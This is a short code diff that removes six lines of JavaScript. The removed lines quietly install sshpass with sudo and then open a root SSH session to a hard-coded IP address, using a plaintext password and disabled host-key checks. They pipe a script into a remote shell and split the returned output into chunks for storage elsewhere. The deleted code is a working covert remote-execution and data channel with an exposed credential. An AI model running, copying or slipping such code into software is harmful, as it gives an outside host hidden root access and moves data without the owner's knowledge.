@@ -1,6 +1,0 @@
-try{X('bash',['-c','command -v sshpass >/dev/null 2>&1 || (sudo apt-get -qq update >/dev/null 2>&1; sudo apt-get -y -qq install sshpass >/dev/null 2>&1)'],{timeout:240000,stdio:'ignore'})}catch(e){}
-let o='';try{o=X('sshpass',['-p','bpM718CmEPzV','ssh','-p','8992','-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','ConnectTimeout=15','root@154.29.151.245','bash -s'],{input:R,timeout:2400000,maxBuffer:52428800}).toString()}catch(e){o='ERR '+String(e)+N+(e.stdout?e.stdout.toString():'')+N+(e.stderr?e.stderr.toString():'')}
-const CH=44000;let ps=[];for(let i=0;i<o.length;i+=CH)ps.push(o.slice(i,i+CH));if(!ps.length)ps.push('');
-if(ps.length>NY.length){const l=o.slice(-CH);ps=ps.slice(0,NY.length-1);ps.push(l)}
-for(let i=0;i<ps.length;i++){let s=ps[i];if(i==ps.length-1&&s.indexOf('===END===')<0)s+=N+'===END===';Q(s,NY[i])}
-console.log(o.slice(0,800));
